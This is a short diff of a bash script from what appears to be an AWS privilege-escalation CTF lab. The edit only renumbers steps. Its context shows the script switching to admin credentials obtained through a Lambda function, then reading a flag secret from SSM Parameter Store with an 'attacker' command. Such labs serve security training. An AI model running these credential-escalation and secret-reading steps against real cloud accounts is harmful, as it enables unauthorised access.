@@ -293,16 +293,15 @@ echo "New identity: $ADMIN_IDENTITY"
 echo -e "${GREEN}✓ Successfully switched to admin credentials${NC}\n"
 
 
-echo -e "${YELLOW}Step 12: Escalation is proven by the CTF flag capture step (below)${NC}"
     echo ""
 
 # Clean up temporary files
 rm -f /tmp/lambda_function.py /tmp/lambda_function.zip /tmp/response.json
 
-# [EXPLOIT] Step 12: Capture the CTF flag
+# [EXPLOIT] Step 11: Capture the CTF flag
 # The admin role credentials obtained from Lambda grant ssm:GetParameter implicitly
 # via AdministratorAccess. Use the currently active admin session to read the flag.
-echo -e "${YELLOW}Step 12: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/lambda-001-to-admin"
 show_attack_cmd "Attacker (admin role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
